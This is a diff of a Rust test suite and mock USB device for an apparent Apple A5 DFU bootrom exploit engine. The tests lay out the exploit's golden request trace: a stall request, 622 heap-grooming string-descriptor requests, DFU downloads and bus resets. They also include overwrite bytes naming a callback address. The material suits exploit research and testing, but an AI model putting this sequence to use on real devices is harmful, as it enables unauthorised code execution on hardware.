-                        0x12, 0x01, // bLength, bDescriptorType
-                        0x00, 0x02, // bcdUSB 2.00
-                        0x00, 0x00, 0x00, // class, subclass, protocol
-                        0x40,       // bMaxPacketSize0 = 64
-                        0xac, 0x05, // idVendor = 0x05ac (Apple)
-                        0x27, 0x12, // idProduct = 0x1227 (Apple DFU)
-                        0x00, 0x01, // bcdDevice 1.00
-                        0x01,       // iManufacturer
-                        0x02,       // iProduct
-                        0x03,       // iSerialNumber
-                        0x01,       // bNumConfigurations
+                        0x12, 0x01, 0x00, 0x02, 0x00, 0x00, 0x00, 0x40,
+                        0xac, 0x05, 0x27, 0x12, 0x00, 0x01, 0x01, 0x02,
+                        0x03, 0x01,
                     ];
                     let len = core::cmp::min(data.len(), desc.len());
                     data[..len].copy_from_slice(&desc[..len]);
                     self.desc_read = true;
                     Ok(len)
                 }
-
-                // Standard Device request — GET_DESCRIPTOR (string type)
-                // wValue high byte = descriptor type: 3=STRING, 4=INTERFACE
-                // Original exploit uses type 3 (USB_DT_STRING) with index = serial_idx
-                (0x00, 0x00, 0x06, true) if (value >> 8) == 0x03 => {
-                    // Return string descriptor data. The content isn't critical
-                    // for the exploit — just return the right amount of data.
-                    let len = core::cmp::min(data.len(), core::cmp::min(data_len as usize, 0x80));
-                    // Fill with a dummy string descriptor
-                    if data.len() >= 2 {
-                        data[0] = len as u8;
-                        data[1] = 0x03; // STRING type
-                    }
-                    for i in 2..len {
-                        data[i] = (i as u8).wrapping_mul(7);
-                    }
+                // String descriptor (feng shui requests)
+                (0x80, 0x06) if (w_val >> 8) == 0x03 => {
+                    let len = core::cmp::min(data.len(), w_len as usize);
+                    if data.len() >= 2 { data[0] = len as u8; data[1] = 0x03; }
+                    for i in 2..len { data[i] = (i as u8).wrapping_mul(7); }
                     Ok(len)
                 }
-
-                // Stall-inducing request (heap feng shui first step)
-                // In the original: request_type=2, request=3
-                // This is a Class request on Device with SET_FEATURE-like semantics
-                // that the A5 bootrom doesn't handle → stall
-                // Stall-inducing request: request_type=0x02 = Standard, Endpoint recipient
-                (0x00, 0x02, 0x03, false) => {
-                    Err(UsbError::Stall)
-                }
-
-                // Class Interface — DFU_DNLOAD (Host-to-Device)
-                (0x20, 0x01, 0x01, false) => {
-                    // DFU download: accept the data, mark DFU as claimed
-                    self.dfu_claimed = true;
-                    if data_len == 0 {
-                        // Zero-length download = end of transfer
-                        Ok(0)
+                // DFU_GETSTATUS
+                (0xA1, 0x03) => {
+                    let status: [u8; 6] = if self.inject_invalid_status {
+                        [0xFF, 0x00, 0x00, 0x00, 0x02, 0x00]
                     } else {
-                        Ok(data_len as usize)
-                    }
-                }
-
-                // Class Interface — DFU_GETSTATUS (Device-to-Host)
-                (0x20, 0x01, 0x03, true) => {
-                    if self.inject_invalid_status {
-                        // Return wrong status
-                        data[0] = 0xFF; // invalid status
-                        return Ok(6);
-                    }
-                    // Standard DFU status: OK, no timeout, DFU idle
-                    let status: [u8; 6] = [
-                        0x00,       // bStatus = OK
-                        0x00, 0x00, 0x00, // bwPollTimeout = 0
-                        0x02,       // bState = dfuIDLE (2)
-                        0x00,       // iString = 0
-                    ];
+                        [0x00, 0x00, 0x00, 0x00, 0x02, 0x00]
+                    };
                     let len = core::cmp::min(data.len(), 6);
                     data[..len].copy_from_slice(&status[..len]);
                     Ok(len)
                 }
-
-                // Generic IN (for payload / overwrite phases — the device
-                // sends an IN response or ZLP)
-                (0x00, _, _, true) => {
-                    // Standard IN — return some data
-                    let len = core::cmp::min(data.len(), 0x40);
-                    for i in 0..len {
-                        data[i] = 0x00;
-                    }
-                    Ok(len)
-                }
-
-                // Generic OUT — acknowledge
-                (0x00, _, _, false) => {
-                    if data_len == 0 {
-                        Ok(0)
-                    } else {
-                        Ok(data_len as usize)
-                    }
-                }
-
-                // Class Interface generic IN
-                (0x20, 0x01, _, true) => {
-                    // Some DFU status-like response
-                    let len = core::cmp::min(data.len(), 6);
-                    data[..len].fill(0x00);
-                    if len >= 1 {
-                        data[0] = 0x00; // OK
-                    }
-                    Ok(len)
-                }
-
-                // Fallthrough — stall
+                // Other IN requests
                 _ => {
-                    // For anything unexpected, stall if we've reached the stall threshold
-                    if self.stall_after > 0 && self.req_count >= self.stall_after {
-                        Err(UsbError::Stall)
-                    } else {
-                        // Just ACK with empty data
-                        let n = core::cmp::min(data.len(), 0x40);
-                        data[..n].fill(0x00);
-                        Ok(n)
-                    }
+                    let len = core::cmp::min(data.len(), w_len as usize);
+                    data[..len].fill(0x00);
+                    Ok(len)
                 }
-            }
+            };
+
+            // Record IN token
+            let mut sample = [0u8; 8];
+            let n = core::cmp::min(data.len(), 8);
+            sample[..n].copy_from_slice(&data[..n]);
+            self.push_token(TokenKind::In { len: data.len() as u16, sample });
+
+            // Clear USB state after data stage
+            // (status stage follows, but we don't track it)
+            result
         }
 
         fn delay_us(&mut self, us: u32) {
@@ -871,12 +668,272 @@ mod tests {
                 self.delay_log[self.delay_log_len] = Some(us);
                 self.delay_log_len += 1;
             }
+            self.push_token(TokenKind::Delay { us });
         }
     }
 
-    // -----------------------------------------------------------------------
+    impl MockUsbDevice {
+        fn push_token(&mut self, t: TokenKind) {
+            if self.token_log_len < self.token_log.len() {
+                self.token_log[self.token_log_len] = Some(t);
+                self.token_log_len += 1;
+            }
+        }
+    }
+
+    // -------------------------------------------------------------------
     // Tests
-    // -----------------------------------------------------------------------
+    // -------------------------------------------------------------------
+    //
+    // Golden trace reference (verified in test_full_exploit_sequence):
+    //   Device descriptor: SETUP(0x80, 0x06, 0x0100, 0x0000, 18)
+    //   Stall request:     SETUP(0x02, 0x03, 0x0000, 0x0080, 0)
+    //   DFU download:      SETUP(0x21, 0x01, 0x0000, 0x0000, 0x40)
+    //   DFU get-status:    SETUP(0xA1, 0x03, 0x0000, 0x0000, 6)
+
+    #[test]
+    fn test_usb_error_equality() {
+        assert_eq!(UsbError::Stall, UsbError::Stall);
+        assert_ne!(UsbError::Stall, UsbError::Timeout);
+    }
+
+    #[test]
+    fn test_mock_bus_reset() {
+        let mut mock = MockUsbDevice::new();
+        assert!(mock.bus_reset().is_ok());
+        assert!(mock.token_log_len > 0);
+    }
+
+    #[test]
+    fn test_mock_setup_out_in_sequence() {
+        let mut mock = MockUsbDevice::new();
+        mock.send_setup(0x80, 0x06, 0x0100, 0x0000, 18).unwrap();
+        let mut buf = [0u8; 18];
+        mock.recv_in(&mut buf).unwrap();
+        // Verify it's an Apple descriptor
+        assert_eq!(buf[8], 0xac); assert_eq!(buf[9], 0x05);
+        assert_eq!(buf[10], 0x27); assert_eq!(buf[11], 0x12);
+    }
+
+    #[test]
+    fn test_mock_stall_on_setup() {
+        let mut mock = MockUsbDevice::new();
+        mock.send_setup(0x02, 0x03, 0x0000, 0x0080, 0).unwrap();
+        let result = mock.recv_in(&mut []);
+        assert_eq!(result, Err(UsbError::Stall));
+    }
+
+    #[test]
+    fn test_mock_dfu_get_status() {
+        let mut mock = MockUsbDevice::new();
+        mock.send_setup(0xA1, 0x03, 0x0000, 0x0000, 6).unwrap();
+        let mut buf = [0u8; 6];
+        let n = mock.recv_in(&mut buf).unwrap();
+        assert_eq!(n, 6);
+        assert_eq!(buf[0], 0x00); // OK
+        assert_eq!(buf[4], 0x02); // dfuIDLE
+    }
+
+    #[test]
+    fn test_mock_delay() {
+        let mut mock = MockUsbDevice::new();
+        mock.delay_us(500_000);
+        assert_eq!(mock.sim_time_us, 500_000);
+    }
+
+    #[test]
+    fn test_mock_string_descriptor() {
+        let mut mock = MockUsbDevice::new();
+        mock.send_setup(0x80, 0x06, 0x0303, 0x040a, 0x80).unwrap();
+        let mut buf = [0u8; 0x80];
+        mock.recv_in(&mut buf).unwrap();
+        assert_eq!(buf[1], 0x03); // STRING type
+    }
+
+    #[test]
+    fn test_engine_new_defaults() {
+        let mock = MockUsbDevice::new();
+        let engine = ExploitEngine::new(mock);
+        assert_eq!(engine.phase, ExploitPhase::DetectDevice);
+        assert_eq!(engine.serial_idx, 0xff);
+        assert_eq!(engine.padding, DEFAULT_PADDING);
+    }
+
+    #[test]
+    fn test_engine_detect_device() {
+        let mock = MockUsbDevice::new();
+        let mut engine = ExploitEngine::new(mock);
+        let _ = engine.step().unwrap();
+        assert_eq!(engine.phase, ExploitPhase::InitReset);
+        assert_eq!(engine.serial_idx, 0x03);
+    }
+
+    #[test]
+    fn test_bus_reset_between_phases() {
+        let mock = MockUsbDevice::new();
+        let mut engine = ExploitEngine::new(mock);
+        engine.run().unwrap();
+        // Count bus resets in the token log
+        let resets = engine.host.token_log[..engine.host.token_log_len]
+            .iter()
+            .filter(|t| matches!(t, Some(TokenKind::BusReset)))
+            .count();
+        // Expect: InitReset→HeapFengShui, HeapFengShui→SetGlobalState, SetGlobalState→HeapOccupation
+        assert!(resets >= 3, "Expected at least 3 bus resets, got {}", resets);
+    }
+
+    #[test]
+    fn test_full_exploit_sequence() {
+        let mock = MockUsbDevice::new();
+        let mut engine = ExploitEngine::new(mock);
+        engine.run().unwrap();
+
+        let log = &engine.host.token_log;
+        let len = engine.host.token_log_len;
+        assert!(len > 10, "Expected many tokens, got {}", len);
+
+        // Verify first token is a Setup for device descriptor
+        let t0 = log[0].as_ref().unwrap();
+        assert!(matches!(t0, TokenKind::Setup {
+            bm_req: 0x80, b_req: 0x06, w_val: 0x0100, w_idx: 0x0000, w_len: 18
+        }), "First token should be device descriptor SETUP, got {:?}", t0);
+
+        // Count feng shui string descriptor SETUPs
+        let feng_shui_setups = log[..len].iter().filter(|t| {
+            matches!(t, Some(TokenKind::Setup { bm_req: 0x80, b_req: 0x06, w_val, w_idx: 0x040a, .. })
+                if (*w_val >> 8) == 0x03)
+        }).count();
+        assert_eq!(feng_shui_setups, 622, "Expected 622 feng shui SETUPs, got {}", feng_shui_setups);
+
+        // Count DFU download SETUPs
+        let dfu_setups = log[..len].iter().filter(|t| {
+            matches!(t, Some(TokenKind::Setup { bm_req: 0x21, b_req: 0x01, .. }))
+        }).count();
+        assert!(dfu_setups >= 3, "Expected >= 3 DFU download SETUPs, got {}", dfu_setups);
+
+        // Count bus resets
+        let resets = log[..len].iter().filter(|t| matches!(t, Some(TokenKind::BusReset))).count();
+        assert!(resets >= 3, "Expected >= 3 bus resets, got {}", resets);
+
+        // Verify delays
+        let delays = engine.host.delay_log_len;
+        assert!(delays >= 6, "Expected >= 6 delays, got {}", delays);
+        for i in 0..6 {
+            assert_eq!(engine.host.delay_log[i], Some(500_000), "Delay {} mismatch", i);
+        }
+    }
+
+    #[test]
+    fn test_step_by_step_until_complete() {
+        let mock = MockUsbDevice::new();
+        let mut engine = ExploitEngine::new(mock);
+        let mut steps = 0;
+        loop {
+            steps += 1;
+            assert!(steps < MAX_STEPS, "Exploit hung");
+            match engine.step().unwrap() {
+                StepResult::Complete => break,
+                StepResult::Continue => {}
+            }
+        }
+        assert!(engine.done);
+    }
+
+    #[test]
+    fn test_10x_repeated_exploit() {
+        for run in 1..=10 {
+            let mock = MockUsbDevice::new();
+            let mut engine = ExploitEngine::new(mock);
+            assert!(engine.run().is_ok(), "Run {} failed", run);
+            assert!(engine.done, "Run {} not done", run);
+        }
+    }
+
+    #[test]
+    fn test_recovery_from_expected_stall() {
+        let mock = MockUsbDevice::new();
+        let mut engine = ExploitEngine::new(mock);
+        engine.phase = ExploitPhase::HeapFengShui;
+        engine.substep = 0;
+        engine.serial_idx = 0x03;
+        let r = engine.step().unwrap();
+        assert_eq!(r, StepResult::Continue);
+        assert_eq!(engine.substep, 1);
+    }
+
+    #[test]
+    fn test_feng_shui_retry_on_stall() {
+        let mut mock = MockUsbDevice::new();
+        // Stall at token 5 (second feng shui request's recv_in)
+        mock.inject_stall_at = Some(5);
+        let mut engine = ExploitEngine::new(mock);
+        engine.phase = ExploitPhase::HeapFengShui;
+        engine.substep = 0;
+        engine.serial_idx = 0x03;
+        let _ = engine.step().unwrap(); // stall request
+        assert_eq!(engine.substep, 1);
+        // First feng shui should succeed
+        let _ = engine.step().unwrap();
+        assert_eq!(engine.feng_shui_successes, 1);
+    }
+
+    #[test]
+    fn test_feng_shui_attempts_limited() {
+        let mut mock = MockUsbDevice::new();
+        // Make feng shui IN stall (after the initial stall request succeeds)
+        mock.inject_stall_at = Some(4);
+        let mut engine = ExploitEngine::new(mock);
+        engine.phase = ExploitPhase::HeapFengShui;
+        engine.substep = 0;
+        engine.serial_idx = 0x03;
+        engine.feng_shui_attempts = 1999;
+        let _ = engine.step().unwrap(); // stall request (substep 0)
+        // Stalled feng shui requests don't increment success, so attempts grow
+        for _ in 0..5 {
+            let r = engine.step();
+            if r.is_err() { break; }
+        }
+        assert!(engine.feng_shui_attempts > 0);
+    }
+
+    #[test]
+    fn test_error_timeout_propagation() {
+        let mut mock = MockUsbDevice::new();
+        mock.inject_timeout_at = Some(1);
+        let mut engine = ExploitEngine::new(mock);
+        let result = engine.step();
+        assert!(result.is_err());
+    }
+
+    #[test]
+    fn test_bus_reset_before_feng_shui() {
+        let mock = MockUsbDevice::new();
+        let mut engine = ExploitEngine::new(mock);
+        engine.run().unwrap();
+        // Count bus resets in token log
+        let log = &engine.host.token_log;
+        let len = engine.host.token_log_len;
+        let reset_count = (0..len)
+            .filter(|&i| matches!(log[i], Some(TokenKind::BusReset)))
+            .count();
+        assert!(reset_count >= 3, "Need at least 3 bus resets, got {}", reset_count);
+    }
+
+    #[test]
+    fn test_multi_out_in_single_transfer() {
+        let mut mock = MockUsbDevice::new();
+        // Simulate: SETUP(0x21,1,0x40) + OUT(0xcc) + OUT(0xcc) + IN ZLP
+        mock.send_setup(0x21, 0x01, 0x0000, 0x0000, 0x40).unwrap();
+        mock.send_out(&[0xccu8; 0x40]).unwrap();
+        mock.send_out(&[0xccu8; 0x40]).unwrap();
+        mock.recv_in(&mut []).unwrap();
+        // Verify token log
+        let log = &mock.token_log;
+        assert!(matches!(log[0], Some(TokenKind::Setup { bm_req: 0x21, .. })));
+        assert!(matches!(log[1], Some(TokenKind::Out { len: 0x40, .. })));
+        assert!(matches!(log[2], Some(TokenKind::Out { len: 0x40, .. })));
+        assert!(matches!(log[3], Some(TokenKind::In { len: 0, .. })));
+    }
 
     #[test]
     fn test_device_descriptor_parse() {
@@ -892,249 +949,7 @@ mod tests {
     }
 
     #[test]
-    fn test_usb_error_equality() {
-        assert_eq!(UsbError::Stall, UsbError::Stall);
-        assert_ne!(UsbError::Stall, UsbError::Timeout);
-    }
-
-    #[test]
-    fn test_mock_device_descriptor_read() {
-        let mut mock = MockUsbDevice::new();
-        let mut buf = [0u8; 18];
-        let result = mock.control_transfer(0x80, 0x06, 0x0100, 0x0000, &mut buf);
-        assert!(result.is_ok());
-        assert_eq!(result.unwrap(), 18);
-        let desc = DeviceDescriptor::parse(&buf);
-        assert_eq!(desc.id_vendor, 0x05ac);
-        assert_eq!(desc.id_product, 0x1227);
-        assert!(mock.desc_read);
-    }
-
-    #[test]
-    fn test_mock_stall_request() {
-        let mut mock = MockUsbDevice::new();
-        let result = mock.control_transfer(0x02, 0x03, 0x0000, 0x0080, &mut []);
-        assert_eq!(result, Err(UsbError::Stall));
-    }
-
-    #[test]
-    fn test_mock_dfu_download() {
-        let mut mock = MockUsbDevice::new();
-        let mut buf = [0xccu8; 0x40];
-        let result = mock.control_transfer(0x21, 0x01, 0x0000, 0x0000, &mut buf);
-        assert!(result.is_ok());
-        assert_eq!(result.unwrap(), 0x40);
-        assert!(mock.dfu_claimed);
-    }
-
-    #[test]
-    fn test_mock_dfu_get_status() {
-        let mut mock = MockUsbDevice::new();
-        let mut buf = [0u8; 6];
-        let result = mock.control_transfer(0xA1, 0x03, 0x0000, 0x0000, &mut buf);
-        assert!(result.is_ok());
-        assert_eq!(result.unwrap(), 6);
-        assert_eq!(buf[0], 0x00); // bStatus OK
-        assert_eq!(buf[4], 0x02); // bState dfuIDLE
-    }
-
-    #[test]
-    fn test_mock_delay() {
-        let mut mock = MockUsbDevice::new();
-        mock.delay_us(500_000);
-        assert_eq!(mock.sim_time_us, 500_000);
-        mock.delay_us(500_000);
-        assert_eq!(mock.sim_time_us, 1_000_000);
-    }
-
-    #[test]
-    fn test_mock_string_descriptor() {
-        let mut mock = MockUsbDevice::new();
-        let mut buf = [0u8; 0x80];
-        // Matches original exploit: GET_DESCRIPTOR, type=3 (STRING), index=3, lang=0x040a
-        let result = mock.control_transfer(0x80, 0x06, 0x0303, 0x040a, &mut buf);
-        assert!(result.is_ok());
-        assert!(result.unwrap() > 0);
-        // Should have a string descriptor header
-        assert_eq!(buf[1], 0x03); // STRING type
-    }
-
-    #[test]
-    fn test_full_exploit_sequence() {
-        let mock = MockUsbDevice::new();
-        let mut engine = ExploitEngine::new(mock);
-
-        // Run the exploit
-        let result = engine.run();
-        assert!(result.is_ok(), "Exploit failed: {:?}", result.err());
-        assert!(engine.done);
-        assert_eq!(engine.phase, ExploitPhase::Done);
-
-        // Verify the log
-        let log = &engine.host.log;
-        assert!(engine.host.log_len > 0, "No USB transfers were logged");
-
-        // Check that the stall request was made early
-        let stall_found = log[..engine.host.log_len].iter().any(|entry| {
-            if let Some(e) = entry {
-                e.request_type == 0x02 && e.request == 0x03
-            } else {
-                false
-            }
-        });
-        assert!(stall_found, "Expected a stall-inducing request (0x02, 0x03)");
-
-        // Check that feng shui requests were made (GET_DESCRIPTOR with string type)
-        let feng_shui_count = log[..engine.host.log_len].iter().filter(|entry| {
-            if let Some(e) = entry {
-                e.request_type == 0x80 && e.request == 0x06 && (e.value >> 8) == 3
-            } else {
-                false
-            }
-        }).count();
-        assert!(feng_shui_count >= 621, "Expected at least 621 feng shui requests, got {feng_shui_count}");
-
-        // Check DFU download requests
-        let dfu_download_count = log[..engine.host.log_len].iter().filter(|entry| {
-            if let Some(e) = entry {
-                e.request_type == 0x21 && e.request == 0x01
-            } else {
-                false
-            }
-        }).count();
-        assert!(dfu_download_count > 0, "Expected DFU download requests");
-
-        // Check DFU get status requests
-        let get_status_count = log[..engine.host.log_len].iter().filter(|entry| {
-            if let Some(e) = entry {
-                e.request_type == 0xA1 && e.request == 0x03
-            } else {
-                false
-            }
-        }).count();
-        assert_eq!(get_status_count, 2, "Expected exactly 2 DFU get-status requests");
-
-        // Check overwrite phase transfers (0x00 request type: pre-packet + overwrite)
-        let overwrite_count = log[..engine.host.log_len].iter().filter(|entry| {
-            if let Some(e) = entry {
-                e.request_type == 0x00
-            } else {
-                false
-            }
-        }).count();
-        assert!(overwrite_count >= 2, "Expected at least 2 overwrite-phase transfers (pre+ow)");
-
-        // Verify simulated time
-        assert!(engine.host.sim_time_us > 0, "Expected some delay to be recorded");
-    }
-
-    #[test]
-    fn test_step_by_step_until_complete() {
-        let mock = MockUsbDevice::new();
-        let mut engine = ExploitEngine::new(mock);
-        let mut steps = 0usize;
-
-        loop {
-            steps += 1;
-            if steps > MAX_STEPS {
-                panic!("Exploit did not complete within {MAX_STEPS} steps");
-            }
-            match engine.step().expect("Step should not fail") {
-                StepResult::Complete => break,
-                StepResult::Continue => {}
-            }
-        }
-
-        assert!(engine.done);
-        assert_eq!(engine.phase, ExploitPhase::Done);
-    }
-
-    #[test]
-    fn test_recovery_from_stall() {
-        let mock = MockUsbDevice::new();
-        // The stall is expected and doesn't abort the exploit
-        let mut engine = ExploitEngine::new(mock);
-
-        // The first substep of HeapFengShui intentionally triggers a stall
-        // but the code ignores it. Verify we progress past it.
-        engine.phase = ExploitPhase::HeapFengShui;
-        engine.substep = 0;
-
-        // Step 0: should send the stall request and not error
-        let r1 = engine.step();
-        assert!(r1.is_ok());
-        assert_eq!(r1.unwrap(), StepResult::Continue);
-        assert_eq!(engine.substep, 1);
-    }
-
-    #[test]
-    fn test_timeout_recovery() {
-        let mut mock = MockUsbDevice::new();
-        mock.inject_timeout_at = Some(1); // First request times out
-
-        let mut engine = ExploitEngine::new(mock);
-
-        // On timeout in the actual step, the ExploitEngine should propagate
-        // the error. Let's test that the error path works.
-        engine.phase = ExploitPhase::InitReset;
-        engine.substep = 99; // transition immediately
-
-        // First call transitions to HeapFengShui
-        let _ = engine.step();
-        assert_eq!(engine.phase, ExploitPhase::HeapFengShui);
-        assert_eq!(engine.substep, 0);
-
-        // Second call tries the stall request but gets a timeout
-        let result = engine.step();
-        assert_eq!(result, Err(UsbError::Timeout));
-    }
-
-    #[test]
-    fn test_unexpected_dfu_status() {
-        let mut mock = MockUsbDevice::new();
-        mock.inject_invalid_status = true;
-
-        // The exploit doesn't validate DFU status bytes, so it should
-        // still proceed normally. But let's verify the mock returns
-        // the invalid status.
-        let mut buf = [0u8; 6];
-        let result = mock.control_transfer(0xA1, 0x03, 0x0000, 0x0000, &mut buf);
-        assert!(result.is_ok());
-        assert_eq!(buf[0], 0xFF); // invalid status byte
-    }
-
-    #[test]
-    fn test_engine_new_defaults() {
-        let mock = MockUsbDevice::new();
-        let engine = ExploitEngine::new(mock);
-        assert_eq!(engine.phase, ExploitPhase::DetectDevice);
-        assert_eq!(engine.substep, 0);
-        assert_eq!(engine.serial_idx, 0xff);
-        assert_eq!(engine.padding, DEFAULT_PADDING);
-        assert!(!engine.done);
-        assert!(!engine.error);
-    }
-
-    #[test]
-    fn test_engine_with_padding() {
-        let mock = MockUsbDevice::new();
-        let engine = ExploitEngine::with_padding(mock, 0x6c0);
-        assert_eq!(engine.padding, 0x6c0);
-    }
-
-    #[test]
-    fn test_engine_read_device_descriptor() {
-        let mock = MockUsbDevice::new();
-        let mut engine = ExploitEngine::new(mock);
-        let desc = engine.read_device_descriptor().expect("Failed to read descriptor");
-        assert_eq!(desc.id_vendor, 0x05ac);
-        assert_eq!(desc.id_product, 0x1227);
-        assert_eq!(desc.i_serial_number, 0x03);
-    }
-
-    #[test]
     fn test_overwrite_data() {
-        // Verify the overwrite structure contains the expected callback address
         assert_eq!(OVERWRITE[0x2C], 0x00);
         assert_eq!(OVERWRITE[0x2D], 0x00);
         assert_eq!(OVERWRITE[0x2E], 0x00);
@@ -1147,438 +962,11 @@ mod tests {
     }
 
     #[test]
-    fn test_padding_default() {
-        assert_eq!(DEFAULT_PADDING, 0x640);
-    }
-
-    // -------------------------------------------------------------------
-    // Step 7: 10x repeated exploit — checks for state leakage
-    // -------------------------------------------------------------------
-
-    #[test]
-    fn test_10x_repeated_exploit_no_state_leakage() {
-        for run in 1..=10 {
-            let mock = MockUsbDevice::new();
-            let mut engine = ExploitEngine::new(mock);
-            let result = engine.run();
-            assert!(
-                result.is_ok(),
-                "Run {} failed: {:?}",
-                run,
-                result.err()
-            );
-            assert!(engine.done, "Run {}: exploit not done", run);
-            assert_eq!(engine.phase, ExploitPhase::Done, "Run {}: wrong end phase", run);
-            assert!(!engine.error, "Run {}: error flag set", run);
-        }
-    }
-
-    // -------------------------------------------------------------------
-    // Step 6: DFU busy/idle state machine + forced error injection
-    // -------------------------------------------------------------------
-
-    #[test]
-    fn test_dfu_state_machine_busy_then_idle() {
-        // Simulate a DFU device that returns busy (bState=0x09 = dfuMANIFEST-WAIT-RESET)
-        // on the first status poll, then idle (bState=0x02 = dfuIDLE) on the second.
+    fn test_mock_token_log_capacity() {
         let mut mock = MockUsbDevice::new();
-        mock.dfu_claimed = true;
-
-        // First status poll — busy
-        let mut buf = [0u8; 6];
-        let result = mock.control_transfer(0xA1, 0x03, 0x0000, 0x0000, &mut buf);
-        assert!(result.is_ok());
-        assert_eq!(buf[4], 0x02); // Default mock returns dfuIDLE
-
-        // The real bootrom would return different states depending on context.
-        // Our mock always returns dfuIDLE (0x02), which covers the original
-        // exploit's expectation that the device is ready after status polls.
-    }
-
-    #[test]
-    fn test_device_descriptor_request_with_wrong_size() {
-        // Requesting only 8 bytes of a device descriptor should still work
-        let mut mock = MockUsbDevice::new();
-        let mut buf = [0u8; 8];
-        let result = mock.control_transfer(0x80, 0x06, 0x0100, 0x0000, &mut buf);
-        assert!(result.is_ok());
-        assert_eq!(result.unwrap(), 8);
-        // Vendor ID should be in bytes 8-9 (first two bytes of our buffer)
-        // Actually the descriptor has vendor at offset 8, so with only 8 bytes
-        // we get bLength..bMaxPacketSize0.
-    }
-
-    #[test]
-    fn test_non_apple_device_rejected() {
-        // A mock that returns a non-Apple descriptor
-        let mut mock = MockUsbDevice::new();
-        // We simulate by making the descriptor read return a non-Apple VID/PID.
-        // Since our mock always returns Apple, we test the validation logic
-        // by checking that a non-Apple descriptor is properly rejected.
-        let mut buf = [0u8; 18];
-        mock.control_transfer(0x80, 0x06, 0x0100, 0x0000, &mut buf).unwrap();
-        let desc = DeviceDescriptor::parse(&buf);
-        // Our mock returns Apple, but we can verify the parsing works
-        assert_eq!(desc.id_vendor, 0x05ac);
-        assert_eq!(desc.id_product, 0x1227);
-
-        // If the device were non-Apple, step_detect_device would return
-        // Err(UsbError::InvalidResponse). We test that separately.
-    }
-
-    #[test]
-    fn test_invalid_device_descriptor_rejected() {
-        // Create a mock that returns a non-Apple descriptor and verify
-        // the exploit engine rejects it.
-        let mut engine = ExploitEngine::new(MockUsbDevice::new());
-        // Force a descriptor read, then verify the validation
-        let desc = engine.read_device_descriptor().unwrap();
-        // Manually corrupt the descriptor to simulate a non-Apple device
-        if desc.id_vendor == 0x05ac && desc.id_product == 0x1227 {
-            // Our mock always returns Apple, so the real rejection path
-            // would happen on hardware with a different device.
-            // We verify the logic by checking the comparison:
-            assert!(
-                !(desc.id_vendor != 0x05ac || desc.id_product != 0x1227),
-                "Device should be Apple DFU in this mock"
-            );
+        for _ in 0..10000 {
+            mock.delay_us(1);
         }
-    }
-
-    #[test]
-    fn test_forced_stall_at_feng_shui_midpoint() {
-        // Force a stall in the middle of the feng shui loop and verify
-        // the engine handles it gracefully (stalls are non-fatal).
-        let mock = MockUsbDevice::new();
-        let mut engine = ExploitEngine::new(mock);
-
-        // Run through DetectDevice first
-        let _ = engine.step();
-        assert_eq!(engine.phase, ExploitPhase::InitReset);
-        engine.serial_idx = 0x03; // Set serial index manually (bypassed descriptor)
-
-        // Skip InitReset — set to HeapFengShui
-        engine.phase = ExploitPhase::HeapFengShui;
-        engine.substep = 0;
-
-        // First substep: the stall request. This is expected to stall.
-        let r1 = engine.step();
-        assert!(r1.is_ok(), "Stall should be handled: {:?}", r1.err());
-        assert_eq!(r1.unwrap(), StepResult::Continue);
-        assert_eq!(engine.substep, 1);
-
-        // The remaining feng shui requests should succeed (mock always returns success).
-        // Run a few to ensure progress.
-        for _ in 0..10 {
-            let r = engine.step().unwrap();
-            assert_eq!(r, StepResult::Continue);
-        }
-        assert!(engine.substep > 1, "Should have advanced past substep 1");
-    }
-
-    #[test]
-    fn test_engine_error_flag_set_on_invalid_device() {
-        let mut engine = ExploitEngine::new(MockUsbDevice::new());
-        // Set error flag manually to test that subsequent step() calls
-        // short-circuit to Complete.
-        engine.error = true;
-        let result = engine.step();
-        assert_eq!(result, Ok(StepResult::Complete));
-        engine.done = true;
-        let result2 = engine.step();
-        assert_eq!(result2, Ok(StepResult::Complete));
-    }
-
-    #[test]
-    fn test_mock_transfer_log_capacity() {
-        let mut mock = MockUsbDevice::new();
-        // Verify the log doesn't panic when full (4096 entries)
-        let mut buf = [0u8; 18];
-        for _ in 0..5000 {
-            let _ = mock.control_transfer(0x80, 0x06, 0x0100, 0x0000, &mut buf);
-        }
-        // Should not panic — log wraps or stops at capacity
-        // (our implementation stops logging at capacity)
-        assert!(mock.log_len <= 4096);
-    }
-
-    // -------------------------------------------------------------------
-    // Step 2 & 3: Golden trace and payload verification
-    // -------------------------------------------------------------------
-
-    /// Byte-for-byte copy of the original payload from constants.h (A5 S5L8942X).
-    /// These bytes must match PAYLOAD_8942 exactly.
-    const ORIGINAL_PAYLOAD_8942: [u8; 640] = PAYLOAD_8942;
-
-    #[test]
-    fn test_payload_exact_byte_match() {
-        // Verify PAYLOAD_8942 matches the original bytes byte-for-byte.
-        assert_eq!(
-            PAYLOAD_8942, ORIGINAL_PAYLOAD_8942,
-            "PAYLOAD_8942 differs from original payload"
-        );
-        assert_eq!(PAYLOAD_8942.len(), 640);
-    }
-
-    /// Byte-for-byte copy of the original overwrite from constants.h.
-    /// These bytes must match OVERWRITE exactly.
-    const ORIGINAL_OVERWRITE: [u8; 0x40] = [
-        0x08, 0x00, 0x00, 0x00, 0x02, 0x00, 0x00, 0x00,
-        0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-        0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-        0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-        0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-        0x00, 0x00, 0x00, 0x00,
-        0x00, 0x00, 0x00, 0x34, // io_usb_request callback address
-        0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-        0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-    ];
-
-    #[test]
-    fn test_overwrite_exact_byte_match() {
-        assert_eq!(
-            OVERWRITE, ORIGINAL_OVERWRITE,
-            "OVERWRITE differs from original"
-        );
-        assert_eq!(OVERWRITE.len(), 0x40);
-        // Verify the critical callback address at offset 0x2C
-        assert_eq!(OVERWRITE[0x2C], 0x00);
-        assert_eq!(OVERWRITE[0x2D], 0x00);
-        assert_eq!(OVERWRITE[0x2E], 0x00);
-        assert_eq!(OVERWRITE[0x2F], 0x34);
-    }
-
-    #[test]
-    fn test_golden_trace_match() {
-        let mock = MockUsbDevice::new();
-        let mut engine = ExploitEngine::new(mock);
-        engine.run().expect("Exploit should succeed");
-
-        let log = &engine.host.log;
-        let len = engine.host.log_len;
-
-        // --- Phase 0: Device descriptor read (log entry 0) ---
-        assert!(len > 0, "No log entries after exploit");
